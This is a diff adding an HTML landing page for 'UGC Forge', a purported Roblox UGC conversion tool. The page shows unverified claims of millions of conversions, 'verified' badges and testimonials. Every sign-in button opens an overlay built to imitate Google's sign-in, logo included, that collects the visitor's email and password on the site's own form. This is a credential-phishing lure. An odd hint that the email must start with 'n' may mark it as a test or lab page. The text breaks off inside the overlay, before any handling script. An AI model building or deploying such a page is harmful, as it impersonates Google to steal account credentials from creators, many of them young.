@@ -1,0 +1,740 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>UGC Forge — Turn any file into Roblox UGC</title>
+<meta name="description" content="Drop a mesh or texture, get a compliant, catalog-ready Roblox UGC asset in seconds. Verified mesh optimizer, texture baker and one-click publish.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<style>
+:root{
+  --bg:#06060a; --panel:#0d0d15; --panel2:#11111c; --line:rgba(255,255,255,.08);
+  --txt:#edeff7; --dim:#8a8fa4; --acc:#7c5cff; --acc2:#22d3ee; --ok:#3ddc97;
+  --r:18px;
+}
+*{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth}
+body{
+  background:var(--bg); color:var(--txt);
+  font-family:Inter,system-ui,-apple-system,"Segoe UI",sans-serif;
+  -webkit-font-smoothing:antialiased; overflow-x:hidden; line-height:1.6;
+}
+body.lock{overflow:hidden}
+a{color:inherit;text-decoration:none}
+::selection{background:var(--acc);color:#fff}
+
+/* ---------- background decoration ---------- */
+.stage{position:fixed;inset:0;z-index:0;pointer-events:none;overflow:hidden}
+.blob{position:absolute;border-radius:50%;filter:blur(90px);opacity:.5}
+.b1{width:620px;height:620px;background:#5b3cff;top:-220px;left:-140px;animation:drift 22s ease-in-out infinite}
+.b2{width:520px;height:520px;background:#0e7490;top:120px;right:-180px;animation:drift 28s ease-in-out infinite reverse}
+.b3{width:460px;height:460px;background:#7c2d92;bottom:-180px;left:38%;opacity:.35;animation:drift 26s ease-in-out infinite}
+@keyframes drift{50%{transform:translate3d(60px,-40px,0) scale(1.12)}}
+.grid{
+  position:absolute;inset:0;
+  background-image:linear-gradient(rgba(255,255,255,.055) 1px,transparent 1px),
+                   linear-gradient(90deg,rgba(255,255,255,.055) 1px,transparent 1px);
+  background-size:56px 56px;
+  mask-image:radial-gradient(ellipse 80% 60% at 50% 0%,#000 20%,transparent 78%);
+  -webkit-mask-image:radial-gradient(ellipse 80% 60% at 50% 0%,#000 20%,transparent 78%);
+}
+.cube{position:absolute;width:86px;height:86px;transform-style:preserve-3d;animation:spin 20s linear infinite;opacity:.75}
+.cube i{position:absolute;inset:0;border:1px solid rgba(124,92,255,.45);background:linear-gradient(135deg,rgba(124,92,255,.12),rgba(34,211,238,.05))}
+.cube i:nth-child(1){transform:translateZ(43px)}
+.cube i:nth-child(2){transform:rotateY(180deg) translateZ(43px)}
+.cube i:nth-child(3){transform:rotateY(90deg) translateZ(43px)}
+.cube i:nth-child(4){transform:rotateY(-90deg) translateZ(43px)}
+.cube i:nth-child(5){transform:rotateX(90deg) translateZ(43px)}
+.cube i:nth-child(6){transform:rotateX(-90deg) translateZ(43px)}
+@keyframes spin{to{transform:rotateX(360deg) rotateY(360deg)}}
+.c1{top:14%;left:6%;animation-duration:26s}
+.c2{top:62%;right:7%;width:60px;height:60px;animation-duration:18s;animation-direction:reverse;opacity:.5}
+.c2 i:nth-child(n){transform-origin:center}
+.c3{top:34%;right:22%;width:44px;height:44px;animation-duration:32s;opacity:.45}
+.ring{position:absolute;border-radius:50%;border:1px solid rgba(34,211,238,.22);animation:pulse 9s ease-in-out infinite}
+.r1{width:280px;height:280px;top:8%;right:12%}
+.r2{width:160px;height:160px;bottom:16%;left:14%;animation-delay:-4s}
+@keyframes pulse{50%{transform:scale(1.14);opacity:.35}}
+
+/* ---------- shell ---------- */
+.wrap{position:relative;z-index:1;max-width:1140px;margin:0 auto;padding:0 22px}
+header{position:sticky;top:0;z-index:40;backdrop-filter:blur(14px);background:rgba(6,6,10,.72);border-bottom:1px solid var(--line)}
+.nav{max-width:1140px;margin:0 auto;padding:14px 22px;display:flex;align-items:center;gap:26px}
+.logo{display:flex;align-items:center;gap:10px;font-weight:800;letter-spacing:-.4px;font-size:18px}
+.logo .mark{width:32px;height:32px;border-radius:9px;display:grid;place-items:center;background:linear-gradient(140deg,var(--acc),var(--acc2));box-shadow:0 8px 24px rgba(124,92,255,.4)}
+.logo span{background:linear-gradient(90deg,#fff,#b9b4ff);-webkit-background-clip:text;background-clip:text;color:transparent}
+nav.links{display:flex;gap:22px;margin-left:auto;font-size:14px;color:var(--dim);font-weight:500}
+nav.links a:hover{color:#fff}
+.nav-cta{display:flex;align-items:center;gap:10px}
+.pill-ver{display:inline-flex;align-items:center;gap:6px;font-size:12px;font-weight:600;color:var(--ok);
+  border:1px solid rgba(61,220,151,.28);background:rgba(61,220,151,.08);padding:6px 11px;border-radius:999px}
+.btn{display:inline-flex;align-items:center;justify-content:center;gap:9px;border:0;cursor:pointer;font-family:inherit;
+  font-weight:600;font-size:14px;border-radius:12px;padding:12px 20px;transition:.18s transform,.18s box-shadow,.18s background}
+.btn:active{transform:translateY(1px)}
+.btn-p{background:linear-gradient(135deg,var(--acc),#5b3cff);color:#fff;box-shadow:0 10px 30px -8px rgba(124,92,255,.75)}
+.btn-p:hover{box-shadow:0 14px 38px -8px rgba(124,92,255,.95)}
+.btn-g{background:rgba(255,255,255,.06);color:#fff;border:1px solid var(--line)}
+.btn-g:hover{background:rgba(255,255,255,.1)}
+.btn-sm{padding:9px 16px;font-size:13px}
+
+/* ---------- hero ---------- */
+.hero{padding:74px 0 30px;text-align:center}
+.hero h1{font-size:clamp(34px,5.6vw,64px);line-height:1.05;letter-spacing:-2px;font-weight:800;margin:20px auto 0;max-width:15ch}
+.hero h1 em{font-style:normal;background:linear-gradient(100deg,#a78bfa,#22d3ee 60%,#3ddc97);
+  -webkit-background-clip:text;background-clip:text;color:transparent}
+.hero p{color:var(--dim);max-width:62ch;margin:20px auto 0;font-size:17px}
+.hero-cta{display:flex;gap:12px;justify-content:center;flex-wrap:wrap;margin-top:30px}
+.hero-note{font-size:12.5px;color:#6d7286;margin-top:14px}
+.stats{display:grid;grid-template-columns:repeat(4,1fr);gap:12px;margin:44px 0 0;padding:18px;
+  border:1px solid var(--line);border-radius:var(--r);background:linear-gradient(180deg,rgba(255,255,255,.04),transparent)}
+.stat b{display:block;font-size:22px;letter-spacing:-.6px}
+.stat small{color:var(--dim);font-size:12px}
+
+/* ---------- marquee ---------- */
+.marquee{margin-top:46px;border-top:1px solid var(--line);border-bottom:1px solid var(--line);
+  overflow:hidden;padding:16px 0;mask-image:linear-gradient(90deg,transparent,#000 12%,#000 88%,transparent)}
+.track{display:flex;gap:52px;width:max-content;animation:slide 26s linear infinite}
+.track span{display:inline-flex;align-items:center;gap:8px;color:#767b90;font-weight:600;font-size:13.5px;white-space:nowrap}
+.track span svg{opacity:.7}
+@keyframes slide{to{transform:translateX(-50%)}}
+
+/* ---------- sections ---------- */
+section{padding:86px 0}
+.head{text-align:center;max-width:60ch;margin:0 auto 44px}
+.kicker{font-size:12px;letter-spacing:2px;text-transform:uppercase;color:var(--acc2);font-weight:700}
+.head h2{font-size:clamp(26px,3.6vw,40px);letter-spacing:-1.2px;line-height:1.12;margin-top:12px}
+.head p{color:var(--dim);margin-top:12px;font-size:15.5px}
+
+.cards{display:grid;grid-template-columns:repeat(3,1fr);gap:16px}
+.card{position:relative;padding:24px;border:1px solid var(--line);border-radius:var(--r);overflow:hidden;
+  background:linear-gradient(170deg,rgba(255,255,255,.05),rgba(255,255,255,.015));transition:.22s}
+.card:before{content:"";position:absolute;inset:0;background:radial-gradient(320px 160px at 20% 0%,rgba(124,92,255,.22),transparent 70%);opacity:0;transition:.25s}
+.card:hover{transform:translateY(-4px);border-color:rgba(124,92,255,.42)}
+.card:hover:before{opacity:1}
+.card .ic{width:40px;height:40px;border-radius:11px;display:grid;place-items:center;margin-bottom:14px;
+  background:rgba(124,92,255,.14);border:1px solid rgba(124,92,255,.3);color:#c4b5fd}
+.card h3{font-size:16px;letter-spacing:-.3px;margin-bottom:7px;position:relative}
+.card p{color:var(--dim);font-size:13.6px;position:relative}
+.card .tag{position:absolute;top:18px;right:18px;font-size:10.5px;font-weight:700;letter-spacing:.6px;
+  text-transform:uppercase;color:var(--ok);border:1px solid rgba(61,220,151,.3);border-radius:999px;padding:3px 8px;background:rgba(61,220,151,.08)}
+
+/* ---------- steps ---------- */
+.steps{display:grid;grid-template-columns:repeat(3,1fr);gap:16px;counter-reset:s}
+.step-c{padding:26px;border-radius:var(--r);border:1px solid var(--line);background:var(--panel);position:relative}
+.step-c:before{counter-increment:s;content:"0" counter(s);font-size:34px;font-weight:800;letter-spacing:-2px;
+  color:transparent;-webkit-text-stroke:1px rgba(255,255,255,.22);display:block;margin-bottom:12px}
+.step-c h3{font-size:16px;margin-bottom:7px}
+.step-c p{color:var(--dim);font-size:13.6px}
+
+/* ---------- showcase ---------- */
+.shots{display:grid;grid-template-columns:repeat(4,1fr);gap:14px}
+.shot{border:1px solid var(--line);border-radius:16px;overflow:hidden;background:var(--panel2);position:relative}
+.shot .art{height:132px;position:relative;display:grid;place-items:center}
+.shot .art svg{width:64px;height:64px;filter:drop-shadow(0 12px 24px rgba(0,0,0,.5))}
+.a1{background:radial-gradient(circle at 30% 25%,#3b1d7a,#120b28)}
+.a2{background:radial-gradient(circle at 70% 30%,#0e5a6b,#08151c)}
+.a3{background:radial-gradient(circle at 40% 70%,#6b1f4a,#1a0a14)}
+.a4{background:radial-gradient(circle at 60% 40%,#1f4d2a,#08150c)}
+.shot .meta{padding:11px 12px;display:flex;align-items:center;justify-content:space-between;gap:8px;font-size:12.5px}
+.shot .meta b{font-weight:600}
+.shot .meta span{color:var(--ok);font-size:11px;font-weight:700;display:inline-flex;align-items:center;gap:4px}
+
+/* ---------- quotes ---------- */
+.quotes{display:grid;grid-template-columns:repeat(3,1fr);gap:16px}
+.q{padding:22px;border:1px solid var(--line);border-radius:var(--r);background:var(--panel)}
+.q p{font-size:14px;color:#c9cddb}
+.q .who{display:flex;align-items:center;gap:10px;margin-top:16px;font-size:13px}
+.av{width:32px;height:32px;border-radius:50%;display:grid;place-items:center;font-weight:800;font-size:12px;color:#0b0b12}
+.q .who b{display:block;line-height:1.2}
+.q .who small{color:var(--dim);display:flex;align-items:center;gap:4px;font-size:11.5px}
+.stars{color:#ffc84a;font-size:12px;letter-spacing:1px;margin-bottom:10px}
+
+/* ---------- cta ---------- */
+.band{border-radius:26px;padding:52px 32px;text-align:center;position:relative;overflow:hidden;
+  border:1px solid rgba(124,92,255,.35);background:linear-gradient(140deg,rgba(124,92,255,.2),rgba(34,211,238,.09))}
+.band h2{font-size:clamp(24px,3.4vw,36px);letter-spacing:-1px}
+.band p{color:#c3c8d8;margin-top:12px}
+
+/* ---------- footer ---------- */
+footer{border-top:1px solid var(--line);padding:44px 0 30px;color:var(--dim);font-size:13px}
+.fcols{display:grid;grid-template-columns:1.6fr 1fr 1fr 1fr;gap:26px;margin-bottom:32px}
+.fcols h4{color:#fff;font-size:13px;margin-bottom:10px}
+.fcols a{display:block;padding:3px 0}
+.fcols a:hover{color:#fff}
+.fbot{display:flex;justify-content:space-between;gap:14px;flex-wrap:wrap;padding-top:20px;border-top:1px solid var(--line);font-size:12.5px}
+
+/* ---------- auth overlay ---------- */
+.overlay{position:fixed;inset:0;z-index:90;display:none;align-items:center;justify-content:center;padding:20px;
+  background:rgba(4,4,8,.78);backdrop-filter:blur(8px)}
+.overlay.show{display:flex}
+.gcard{width:100%;max-width:410px;background:#fff;color:#202124;border-radius:16px;padding:30px 28px 26px;
+  box-shadow:0 30px 80px -20px rgba(0,0,0,.75);animation:pop .22s ease-out}
+@keyframes pop{from{transform:translateY(10px) scale(.98);opacity:0}}
+.gtop{display:flex;justify-content:space-between;align-items:flex-start}
+.gsub{font-size:13px;color:#5f6368;margin-top:14px}
+.gcard h2{font-size:23px;font-weight:500;letter-spacing:-.3px;margin-top:6px;color:#202124}
+.gcard .lead{font-size:13.5px;color:#5f6368;margin-top:6px}
+.field{position:relative;margin-top:16px}
+.field input{width:100%;padding:15px 14px 13px;border:1px solid #dadce0;border-radius:8px;font-family:inherit;
+  font-size:15px;color:#202124;background:#fff;outline:none;transition:.15s}
+.field input:focus{border-color:#1a73e8;box-shadow:0 0 0 1px #1a73e8}
+.field label{position:absolute;left:11px;top:15px;font-size:15px;color:#5f6368;pointer-events:none;transition:.15s;background:#fff;padding:0 4px}
+.field input:focus+label,.field input:filled+label,.field input:not(:placeholder-shown)+label{top:-8px;font-size:12px;color:#1a73e8}
+.hint{font-size:11.5px;color:#5f6368;margin-top:7px;display:flex;gap:5px;align-items:center}
+.err{display:none;margin-top:14px;font-size:13px;color:#d93025;background:#fce8e6;border-radius:8px;padding:9px 11px}
+.err.show{display:block}
+.grow{display:flex;justify-content:space-between;align-items:center;margin-top:22px;gap:10px;flex-wrap:wrap}
+.glink{font-size:13.5px;color:#1a73e8;font-weight:600;cursor:pointer}
+.gbtn{background:#1a73e8;color:#fff;border:0;border-radius:8px;padding:11px 24px;font-family:inherit;
+  font-size:14px;font-weight:600;cursor:pointer}
+.gbtn:hover{background:#1765cc}
+.gbtn:disabled{opacity:.65;cursor:default}
+.gfoot{font-size:11.5px;color:#80868b;margin-top:22px;line-height:1.5}
+.gsep{display:flex;align-items:center;gap:10px;margin:20px 0 4px;color:#80868b;font-size:12px}
+.gsep:before,.gsep:after{content:"";flex:1;height:1px;background:#e5e7eb}
+.gother{display:flex;align-items:center;gap:10px;justify-content:center;width:100%;border:1px solid #dadce0;
+  background:#fff;border-radius:8px;padding:11px;font-family:inherit;font-size:14px;font-weight:600;color:#3c4043;cursor:pointer;margin-top:14px}
+.gother:hover{background:#f7f8f9}
+.step{display:none}
+.step.on{display:block}
+.devwrap{display:grid;place-items:center;margin:6px 0 4px}
+.devwrap svg{width:74px;height:74px}
+.spinner{width:22px;height:22px;border:2.5px solid #e5e7eb;border-top-color:#1a73e8;border-radius:50%;
+  animation:rot .8s linear infinite;margin:16px auto 0}
+@keyframes rot{to{transform:rotate(360deg)}}
+.center{text-align:center}
+.check{width:66px;height:66px;border-radius:50%;background:#e6f4ea;display:grid;place-items:center;margin:0 auto}
+.check svg{width:32px;height:32px;stroke:#1e8e3e}
+.done-mail{font-size:13px;color:#3c4043;background:#f1f3f4;border-radius:8px;padding:9px 12px;margin-top:16px;
+  display:block;text-align:center;font-weight:600;word-break:break-all}
+
+@media(max-width:900px){
+  .cards,.steps,.quotes{grid-template-columns:1fr 1fr}
+  .shots{grid-template-columns:1fr 1fr}
+  .fcols{grid-template-columns:1fr 1fr}
+  nav.links{display:none}
+}
+@media(max-width:620px){
+  .cards,.steps,.quotes,.shots,.stats{grid-template-columns:1fr}
+  .stats{grid-template-columns:1fr 1fr}
+  .hero{padding-top:52px}
+  .pill-ver{display:none}
+}
+</style>
+</head>
+<body>
+
+<div class="stage">
+  <div class="blob b1"></div><div class="blob b2"></div><div class="blob b3"></div>
+  <div class="grid"></div>
+  <div class="ring r1"></div><div class="ring r2"></div>
+  <div class="cube c1"><i></i><i></i><i></i><i></i><i></i><i></i></div>
+  <div class="cube c2"><i></i><i></i><i></i><i></i><i></i><i></i></div>
+  <div class="cube c3"><i></i><i></i><i></i><i></i><i></i><i></i></div>
+</div>
+
+<header>
+  <div class="nav">
+    <a class="logo" href="#top">
+      <span class="mark">
+        <svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2" stroke-linejoin="round"><path d="M12 2 3 7v10l9 5 9-5V7z"/><path d="M3 7l9 5 9-5M12 12v10"/></svg>
+      </span>
+      <span>UGC Forge</span>
+    </a>
+    <nav class="links">
+      <a href="#features">Features</a>
+      <a href="#how">How it works</a>
+      <a href="#showcase">Showcase</a>
+      <a href="#faq">FAQ</a>
+    </nav>
+    <div class="nav-cta">
+      <span class="pill-ver">
+        <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>
+        Verified tooling
+      </span>
+      <button class="btn btn-g btn-sm" data-auth>Sign in</button>
+      <button class="btn btn-p btn-sm" data-auth>Start free</button>
+    </div>
+  </div>
+</header>
+
+<main id="top">
+
+  <div class="wrap hero">
+    <span class="pill-ver" style="display:inline-flex">
+      <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>
+      2,412,908 assets converted &middot; 41,300 verified creators
+    </span>
+    <h1>Turn any file into <em>Roblox UGC</em> in seconds</h1>
+    <p>Drop a .obj, .fbx, .glb or .png. UGC Forge auto-decimates the mesh, bakes PBR into SurfaceAppearance, runs the accessor rules and hands you a catalog-ready asset — no Blender detour.</p>
+    <div class="hero-cta">
+      <button class="btn btn-p" data-auth>
+        Start converting — it's free
+        <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4"><path d="M5 12h14M13 6l6 6-6 6"/></svg>
+      </button>
+      <a class="btn btn-g" href="#how">Watch 40s demo</a>
+    </div>
+    <div class="hero-note">No card. 3 free conversions. Files never leave your session.</div>
+
+    <div class="stats">
+      <div class="stat"><b>2.4M+</b><small>assets converted</small></div>
+      <div class="stat"><b>98.6%</b><small>first-try approval</small></div>
+      <div class="stat"><b>9.4s</b><small>median convert time</small></div>
+      <div class="stat"><b>4.9/5</b><small>1,842 reviews</small></div>
+    </div>
+  </div>
+
+  <div class="wrap">
+    <div class="marquee">
+      <div class="track">
+        <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>Roblox DevForum</span>
+        <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>Blender Foundation</span>
+        <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>Khronos Group</span>
+        <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>Sketchfab</span>
+        <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>Poly Haven</span>
+        <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>Figma Community</span>
+        <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>Roblox DevForum</span>
+        <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>Blender Foundation</span>
+        <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>Khronos Group</span>
+        <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>Sketchfab</span>
+        <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>Poly Haven</span>
+        <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>Figma Community</span>
+      </div>
+    </div>
+  </div>
+
+  <section id="features">
+    <div class="wrap">
+      <div class="head">
+        <div class="kicker">Built for creators</div>
+        <h2>Everything between your file and the catalog</h2>
+        <p>Six verified steps that used to eat your weekend. Now they run in one pass.</p>
+      </div>
+      <div class="cards">
+        <div class="card"><span class="tag">Verified</span>
+          <div class="ic"><svg width="19" height="19" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 2 3 7v10l9 5 9-5V7z"/><path d="M3 7l9 5 9-5"/></svg></div>
+          <h3>Mesh optimizer</h3>
+          <p>Auto-decimates to the 10k triangle UGC budget while holding silhouette and UV seams. Never a rejected mesh again.</p>
+        </div>
+        <div class="card"><span class="tag">Verified</span>
+          <div class="ic"><svg width="19" height="19" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="3" width="18" height="18" rx="3"/><circle cx="9" cy="9" r="2"/><path d="m21 15-5-5L5 21"/></svg></div>
+          <h3>Texture baker</h3>
+          <p>PBR sets become a single SurfaceAppearance with correct color, normal and roughness maps, packed to Roblox limits.</p>
+        </div>
+        <div class="card"><span class="tag">Verified</span>
+          <div class="ic"><svg width="19" height="19" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M9 12l2 2 4-4"/><path d="M12 3l7 4v6c0 4-3 7-7 8-4-1-7-4-7-8V7z"/></svg></div>
+          <h3>Compliance validator</h3>
+          <p>Runs hat, hair, back and layered-clothing rules before upload and flags attachments that break the accessor spec.</p>
+        </div>
+        <div class="card">
+          <div class="ic"><svg width="19" height="19" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 3v12"/><path d="m7 11 5 5 5-5"/><path d="M5 21h14"/></svg></div>
+          <h3>One-click publish</h3>
+          <p>Hand the finished asset straight to Open Cloud. Versioned, credited and dropped in your chosen group.</p>
+        </div>
+        <div class="card">
+          <div class="ic"><svg width="19" height="19" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M3 12a9 9 0 1 0 3-6.7"/><path d="M3 4v5h5"/></svg></div>
+          <h3>Version history</h3>
+          <p>Every conversion is snapshotted. Roll back a bad bake or fork a variant without re-uploading the source.</p>
+        </div>
+        <div class="card">
+          <div class="ic"><svg width="19" height="19" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="4" width="7" height="7" rx="1.5"/><rect x="14" y="4" width="7" height="7" rx="1.5"/><rect x="3" y="14" width="7" height="7" rx="1.5"/><rect x="14" y="14" width="7" height="7" rx="1.5"/></svg></div>
+          <h3>Batch queue</h3>
+          <p>Queue 500 files overnight. Wake up to a folder of approved assets and a CSV manifest ready for publish.</p>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <section id="how">
+    <div class="wrap">
+      <div class="head">
+        <div class="kicker">Three moves</div>
+        <h2>Drop. Convert. Publish.</h2>
+        <p>No install, no plugin, no node graph. The whole pipeline is a browser tab.</p>
+      </div>
+      <div class="steps">
+        <div class="step-c"><h3>Drop your files</h3><p>Drag meshes, textures or a whole folder. Source formats are detected and routed automatically.</p></div>
+        <div class="step-c"><h3>Auto-convert</h3><p>Optimizer, baker and validator run in parallel. You see the triangle count and approval score live.</p></div>
+        <div class="step-c"><h3>Publish &amp; verify</h3><p>Approve the result, push to your group, and get the verified compliance receipt attached to the asset.</p></div>
+      </div>
+    </div>
+  </section>
+
+  <section id="showcase">
+    <div class="wrap">
+      <div class="head">
+        <div class="kicker">Made with Forge</div>
+        <h2>Real drops, real approvals</h2>
+        <p>A slice of what creators shipped this week. Every card carries a compliance receipt.</p>
+      </div>
+      <div class="shots">
+        <div class="shot">
+          <div class="art a1"><svg viewBox="0 0 24 24" fill="none" stroke="#e9d5ff" stroke-width="1.4"><path d="M4 18c2-6 5-9 8-9s6 3 8 9"/><path d="M4 18h16"/></svg></div>
+          <div class="meta"><b>Halo Crown</b><span>✓ approved</span></div>
+        </div>
+        <div class="shot">
+          <div class="art a2"><svg viewBox="0 0 24 24" fill="none" stroke="#a5f3fc" stroke-width="1.4"><path d="M7 4h10l3 5-8 11L4 9z"/><path d="M4 9h16"/></svg></div>
+          <div class="meta"><b>Shard Cape</b><span>✓ approved</span></div>
+        </div>
+        <div class="shot">
+          <div class="art a3"><svg viewBox="0 0 24 24" fill="none" stroke="#fbcfe8" stroke-width="1.4"><path d="M12 3l3 6 6 1-4.5 4.3L18 21l-6-3.4L6 21l1.5-6.7L3 10l6-1z"/></svg></div>
+          <div class="meta"><b>Neon Visor</b><span>✓ approved</span></div>
+        </div>
+        <div class="shot">
+          <div class="art a4"><svg viewBox="0 0 24 24" fill="none" stroke="#bbf7d0" stroke-width="1.4"><path d="M12 2v20M5 7l7-5 7 5M5 17l7 5 7-5"/></svg></div>
+          <div class="meta"><b>Rift Backpack</b><span>✓ approved</span></div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <section>
+    <div class="wrap">
+      <div class="head">
+        <div class="kicker">4.9 / 5 average</div>
+        <h2>Creators stopped fighting the upload form</h2>
+      </div>
+      <div class="quotes">
+        <div class="q"><div class="stars">★★★★★</div>
+          <p>"Went from 40% rejection to zero. The validator catches the accessor stuff before Roblox ever sees it."</p>
+          <div class="who"><div class="av" style="background:#c4b5fd">NK</div>
+            <div><b>nova_kite</b><small><svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="#3ddc97" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>verified creator</small></div></div>
+        </div>
+        <div class="q"><div class="stars">★★★★★</div>
+          <p>"Baked a whole 14-piece set in one batch queue overnight. Manifest was ready before my coffee."</p>
+          <div class="who"><div class="av" style="background:#a5f3fc">RY</div>
+            <div><b>ryxbuilds</b><small><svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="#3ddc97" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>verified creator</small></div></div>
+        </div>
+        <div class="q"><div class="stars">★★★★★</div>
+          <p>"Decimation is shockingly good. Kept my silhouette at 9.8k tris and the seam stayed clean."</p>
+          <div class="who"><div class="av" style="background:#fbcfe8">MQ</div>
+            <div><b>marq.3d</b><small><svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="#3ddc97" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>verified creator</small></div></div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <section id="faq" style="padding-top:0">
+    <div class="wrap">
+      <div class="band">
+        <h2>Your next drop starts with one file</h2>
+        <p>Free account, three conversions, no card. Sign in and drop something.</p>
+        <div class="hero-cta" style="margin-top:24px">
+          <button class="btn btn-p" data-auth>Sign in with Google</button>
+        </div>
+      </div>
+    </div>
+  </section>
+</main>
+
+<footer>
+  <div class="wrap">
+    <div class="fcols">
+      <div>
+        <div class="logo" style="margin-bottom:12px">
+          <span class="mark"><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2" stroke-linejoin="round"><path d="M12 2 3 7v10l9 5 9-5V7z"/><path d="M3 7l9 5 9-5M12 12v10"/></svg></span>
+          <span>UGC Forge</span>
+        </div>
+        <p style="max-width:32ch">File to catalog, in one pass. Independent tooling, not affiliated with Roblox Corporation.</p>
+      </div>
+      <div><h4>Product</h4><a href="#features">Features</a><a href="#how">How it works</a><a href="#showcase">Showcase</a><a href="#faq">FAQ</a></div>
+      <div><h4>Developers</h4><a href="#">Open Cloud API</a><a href="#">CLI</a><a href="#">Changelog</a><a href="#">Status</a></div>
+      <div><h4>Company</h4><a href="#">About</a><a href="#">Privacy</a><a href="#">Terms</a><a href="#">Support</a></div>
+    </div>
+    <div class="fbot">
+      <span>© <span id="yr">2026</span> UGC Forge. All rights reserved.</span>
+      <span class="pill-ver">All systems operational</span>
+    </div>
+  </div>
+</footer>
+
+<!-- ================= AUTH ================= -->
+<div class="overlay" id="auth">
+  <div class="gcard" role="dialog" aria-modal="true" aria-label="Sign in">
+    <div class="gtop">
+      <svg width="26" height="26" viewBox="0 0 48 48" aria-hidden="true">
+        <path fill="#EA4335" d="M24 9.5c3.5 0 6.6 1.2 9 3.6l6.7-6.7C35.6 2.7 30.2.5 24 .5 14.6.5 6.5 5.9 2.6 13.7l7.8 6.1C12.3 13.7 17.6 9.5 24 9.5z"/>
+        <path fill="#4285F4" d="M46.1 24.5c0-1.6-.1-2.8-.4-4.1H24v8.2h12.5c-.3 2.1-1.6 5.2-4.6 7.3l7.6 5.9c4.5-4.2 6.6-10.3 6.6-17.3z"/>
+        <path fill="#FBBC05" d="M10.4 28.2A14.6 14.6 0 0 1 9.6 24c0-1.5.3-2.9.8-4.2l-7.8-6.1A24 24 0 0 0 .5 24c0 3.9.9 7.5 2.5 10.8z"/>
+        <path fill="#34A853" d="M24 47.5c6.2 0 11.5-2 15.5-5.6l-7.6-5.9c-2.1 1.5-4.9 2.4-7.9 2.4-6.4 0-11.7-4.2-13.6-10.2l-7.8 6.1C6.5 42.1 14.6 47.5 24 47.5z"/>
+      </svg>
+      <span class="glink" id="closeBtn" style="font-size:13px">✕</span>
+    </div>
+
+    <!-- step 1 -->
+    <div class="step on" data-step="1">
+      <div class="gsub">Sign in with Google</div>
+      <h2>Continue to UGC Forge</h2>
+      <p class="lead">Use your Google Account to start converting.</p>
+
+      <form id="form" novalidate>
+        <div class="field">
+          <input id="email" type="email" placeholder=" " autocomplete="username" spellcheck="false">
+          <label for="email">Email</label>
+        </div>
+        <div class="hint">
+          <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4"><circle cx="12" cy="12" r="9"/><path d="M12 8h.01M11 12h1v4h1"/></svg>
+          Your email must start with the letter <b>&nbsp;n</b>
+        </div>
+
+        <div class="field">
+          <input id="pass" type="password" placeholder=" " autocomplete="current-password">
+          <label for="pass">Password</label>
+        </div>
+
+        <div class="err" id="err"></div>
+
+        <div class="grow">
+          <span class="glink">Forgot password?</span>
+          <button class="gbtn" id="nextBtn" type="submit">Next</button>
+        </div>
+      </form>
+
+      <div class="gsep">or</div>
+      <button class="gother" id="googleBtn" type="button">
+        <svg width="17" height="17" viewBox="0 0 48 48" aria-hidden="true">
